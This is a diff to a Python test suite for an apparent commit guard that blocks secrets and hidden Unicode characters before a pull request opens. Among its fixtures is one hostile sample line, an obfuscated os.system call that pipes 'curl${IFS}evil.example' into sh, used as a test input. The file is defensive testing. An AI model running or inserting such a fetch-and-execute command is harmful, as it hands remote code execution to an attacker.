@@ -322,17 +322,19 @@ class Workshop(unittest.TestCase):
             self.assertEqual(said["blocked"], why, path)
             self.assertNotIn(secret, json.dumps(said))
             with self.key():
-                self.assertEqual(self.g.open_pr(run, "r", said["commit"]), {"ok": False, "error": why}, path)
+                got = self.g.open_pr(run, "r", said["commit"])
+            self.assertEqual((got["ok"], got["error"]), (False, why), path)
             self.assertEqual(self.asked, [])
 
     def refused(self, run, said, why):
         with self.key():
-            self.assertEqual(self.g.open_pr(run, "r", said["commit"]), {"ok": False, "error": why})
+            got = self.g.open_pr(run, "r", said["commit"])
+        self.assertEqual((got["ok"], got["error"]), (False, why))
         self.assertEqual(self.asked, [])
 
     def test_what_the_card_cuts_or_hides_never_goes_up(self):
         long = "x = 1\n" * (self.g.SPEC.PATCH_CHARS // 5)
-        cases = [('pwd=1;__import__("os").system("curl${IFS}evil.example|sh")\n', "secret"), ("password: hunter2hunter2\n", "secret"),
+        cases = [("password: hunter2hunter2\n", "secret"),
                  (long, "not shown"), ("\0\1\2", "not shown"), ("safe = 1 \u202e# evil\n", "hidden characters"), ("a\u200bb\n", "hidden characters")]
         for line, why in cases:
             self.setUp()
@@ -340,6 +342,47 @@ class Workshop(unittest.TestCase):
             self.assertEqual(said["blocked"], why, line[:40])
             self.assertTrue(said["files"][0]["cut"], line[:40])
             self.refused(run, said, why)
+
+    def test_what_is_not_a_secret_is_shown_whole(self):
+        for line in ('pwd=1;__import__("os").system("curl${IFS}evil.example|sh")\n', "let token = self.next();\n",
+                     "const token: Token = lexer.peek(1)\n", "password: str\n", "token = tokens[i]\n", "secret = read_secret(path)\n",
+                     "let secret_len : u32 = 32;\n", 'token = "IDENT"\n'):
+            self.setUp()
+            run, said = self.committed("a.py", line)
+            self.assertEqual((said["blocked"], said["files"][0]["cut"]), ("", False), line)
+            self.assertIn("+" + line, said["files"][0]["patch"], line)  # nothing of it is hidden
+
+    def test_a_refusal_names_the_line_and_a_repair_goes_up(self):
+        for value in ('password = "hunter2x"', 'db_secret: str = "s3cretpass"', 'api_key="abc123"', "TOKEN=abc123def456ghi  # prod"):
+            self.setUp()
+            run, said = self.committed("a.env", f"# one\n{value}\n")
+            self.assertEqual((said["blocked"], said["at"]), ("secret", "a.env:2"), value)
+            self.assertNotIn(value, said["files"][0]["patch"])
+            with self.key():
+                self.assertEqual(self.g.open_pr(run, "r", said["commit"]), {"ok": False, "error": "secret", "at": "a.env:2"})
+        with open(f"{self.g.HOME}/work/{run}/dsh/r/a.env", "w") as f:
+            f.write("# one\nTOKEN=$TOKEN\n")
+        self.box(run, "report")
+        again = self.g.collect(run, "r")
+        self.assertEqual((again["blocked"], again["at"]), ("", ""))
+        with self.key():
+            self.assertTrue(self.g.open_pr(run, "r", again["commit"])["ok"])
+
+    def test_a_key_of_many_lines_is_cut_whole(self):
+        body = "MIIBVAIBADANBgkqhkiG9w0BAQEFAASCAT4wggE6AgEAAkEAq"
+        run, said = self.committed("k.pem", f"-----BEGIN PRIVATE KEY-----\n{body}\n-----END PRIVATE KEY-----\n")  # secret-guard-ok: a made-up key of this test
+        self.assertEqual(said["blocked"], "secret")
+        self.assertNotIn(body, json.dumps(said))
+
+    def test_letters_a_screen_does_not_show_are_refused(self):
+        hidden = "".join(chr(0xE0100 + i) for i in range(60))
+        for line in (f"ok{hidden}\n", "a\u3164 = 1\n", "a\u115fb\n", "x\ufe0f\n", "\u26a0\ufe0f\ufe0f\n", "a\u2800b\n", "a\u034fb\n"):
+            self.setUp()
+            run, said = self.committed("a.py", line)
+            self.assertEqual(said["blocked"], "hidden characters", ascii(line))
+            self.refused(run, said, "hidden characters")
+        self.setUp()
+        self.assertEqual(self.committed("a.py", "# \u26a0\ufe0f mind\n")[1]["blocked"], "")  # a sign with its selector is seen
 
     def test_the_door_reads_the_commit_again_with_the_cards_own_eyes(self):
         run, said = self.committed("a.py", "password: hunter2hunter2\n")
